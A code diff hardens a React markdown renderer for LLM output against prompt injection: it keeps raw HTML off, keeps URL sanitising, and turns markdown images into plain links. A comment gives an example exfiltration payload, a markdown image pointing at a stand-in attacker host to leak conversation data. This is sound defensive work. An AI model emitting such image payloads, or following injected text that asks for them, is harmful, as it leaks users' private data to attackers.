@@ -7,7 +7,15 @@ import type { Components } from "react-markdown";
  * tables show formatted instead of raw (**stars**, `backticks`, etc.). Elements
  * are mapped to the app's design tokens rather than relying on a prose plugin.
  * GFM (remark-gfm) adds tables, strikethrough and autolinks.
+ *
+ * Security: the text is LLM output and can be steered by prompt injection (e.g.
+ * from an uploaded CV), so it is treated as untrusted. Raw HTML is never rendered
+ * (no rehype-raw) and react-markdown's default urlTransform is kept, which blanks
+ * javascript: and other unsafe URLs.
  */
+const linkClassName =
+  "text-primary underline underline-offset-2 hover:text-primary-hover break-words";
+
 const components: Components = {
   p: ({ children }) => <p className="mb-sm last:mb-0 leading-relaxed">{children}</p>,
   strong: ({ children }) => <strong className="font-bold text-on-surface">{children}</strong>,
@@ -17,11 +25,22 @@ const components: Components = {
       href={href}
       target="_blank"
       rel="noopener noreferrer"
-      className="text-primary underline underline-offset-2 hover:text-primary-hover break-words"
+      className={linkClassName}
     >
       {children}
     </a>
   ),
+  // Never emit <img>: the browser fetches an image URL on render with no click,
+  // so `![](https://attacker/?q=<data>)` would leak conversation data. Images
+  // become a plain link the user has to choose to follow.
+  img: ({ src, alt }) =>
+    src ? (
+      <a href={src} target="_blank" rel="noopener noreferrer" className={linkClassName}>
+        {alt || src}
+      </a>
+    ) : (
+      <>{alt}</>
+    ),
   ul: ({ children }) => <ul className="mb-sm last:mb-0 ps-lg list-disc space-y-xs">{children}</ul>,
   ol: ({ children }) => (
     <ol className="mb-sm last:mb-0 ps-lg list-decimal space-y-xs">{children}</ol>
